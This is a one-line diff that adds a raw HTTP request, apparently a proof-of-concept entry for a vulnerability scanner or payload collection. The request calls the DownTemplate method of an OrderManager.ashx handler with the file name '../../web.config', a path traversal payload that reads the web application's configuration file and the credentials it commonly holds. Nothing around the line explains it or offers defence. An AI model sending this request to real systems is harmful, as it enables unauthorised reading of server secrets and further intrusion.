@@ -1,0 +1,1 @@
+GET /SystemManager/OrderManager/OrderManager.ashx?Method=DownTemplate&fileName=../../web.config HTTP/1.1
